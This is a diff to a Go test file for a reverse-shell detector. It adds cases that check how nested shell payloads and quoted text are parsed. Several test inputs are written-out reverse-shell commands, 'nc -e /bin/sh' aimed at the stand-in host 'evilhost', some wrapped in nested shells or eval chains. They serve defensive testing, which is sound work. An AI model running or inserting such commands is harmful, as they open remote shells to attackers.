@@ -364,6 +364,17 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "nc -e in dash nested subshells", processes: []Process{{PID: 1, User: "1000", Command: "sh -c ((nc -e /bin/sh evilhost 4444))", Name: "sh"}}, wantCount: 1},
 		{name: "nc -e in a substitution inside arithmetic", processes: []Process{{PID: 1, User: "1000", Command: "bash -c echo $(( $(nc -e /bin/sh evilhost 4444) + 1 ))", Name: "bash"}}, wantCount: 1},
 		{name: "deeply nested shell payloads", processes: []Process{{PID: 1, User: "1000", Command: `sh -c eval eval eval eval eval 'echo bash -i'`, Name: "sh"}}, wantCount: 1},
+		// A nested shell's -c payload is shell code: the shell removes its
+		// quotes before running it, so its words are read as code. A shell's
+		// own argv keeps its quotes, so quoted text there stays text.
+		{name: "ruby -E in a quoted nested payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -c sh -c 'ruby -E UTF-8 s.rb tcp'`, Name: "bash"}}, wantCount: 0},
+		{name: "nc -e in a single-quoted nested payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -c sh -c 'nc -e /bin/sh evilhost 4444'`, Name: "bash"}}, wantCount: 1},
+		{name: "nc -e in a double-quoted nested payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -c sh -c "nc -e /bin/sh evilhost 4444"`, Name: "bash"}}, wantCount: 1},
+		{name: "nc -e three shells deep", processes: []Process{{PID: 1, User: "1000", Command: `bash -c sh -c "dash -c 'nc -e /bin/sh evilhost 4444'"`, Name: "bash"}}, wantCount: 1},
+		{name: "nc -e in an unclosed quoted payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -c sh -c 'nc -e /bin/sh evilhost 4444`, Name: "bash"}}, wantCount: 1},
+		{name: "quoted text in a nested payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -c sh -c 'echo "a; nc -e /bin/sh h 4444"'`, Name: "bash"}}, wantCount: 0},
+		{name: "quoted text in a shell's own argv", processes: []Process{{PID: 1, User: "1000", Command: `bash -c echo 'x; nc -e /bin/sh h 4444'`, Name: "bash"}}, wantCount: 0},
+		{name: "quoted text in a busybox shell's argv", processes: []Process{{PID: 1, User: "1000", Command: `busybox sh -c echo 'x; nc -e /bin/sh h 4444'`, Name: "busybox"}}, wantCount: 0},
 		{
 			name: "powershell TCP reverse shell stays detected",
 			processes: []Process{
